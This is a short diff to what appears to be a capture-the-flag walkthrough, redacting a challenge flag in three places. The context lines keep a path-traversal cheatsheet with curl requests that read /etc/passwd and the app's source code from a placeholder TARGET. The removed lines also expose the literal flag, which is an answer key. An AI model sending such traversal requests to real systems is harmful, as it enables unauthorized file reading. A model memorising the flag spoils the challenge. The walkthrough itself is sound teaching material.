@@ -200,7 +200,7 @@ Content-Type: text/html; charset=utf-8
 ```
 
 ```html
-<h2>Admin Panel</h2><p>Nice work. Here's your flag: <strong>safctf{e9e46fabe7b282f4eb4eff39b378eff3}</strong></p>
+<h2>Admin Panel</h2><p>Nice work. Here's your flag: <strong>safctf{REDACTED}</strong></p>
 ```
 
 **What to look for:** the `<strong>` element holds the flag.
@@ -223,7 +223,7 @@ Content-Type: text/html; charset=utf-8
 The flag appears in the body of the authenticated `/admin` response:
 
 ```
-safctf{e9e46fabe7b282f4eb4eff39b378eff3}
+safctf{REDACTED}
 ```
 
 Copy the value between `<strong>` and `</strong>`.
@@ -281,7 +281,7 @@ is a rule every developer has to enforce.
 - Save to your cheatsheet:
   `curl -s "http://TARGET/view?file=../../etc/passwd"` and
   `curl -s "http://TARGET/view?file=/app/app.py"`.
-- **Flag:** `safctf{e9e46fabe7b282f4eb4eff39b378eff3}`
+- **Flag:** `safctf{REDACTED}`
 
 You just turned a simple "view a file" feature into admin access — that is a great
 first traversal win.
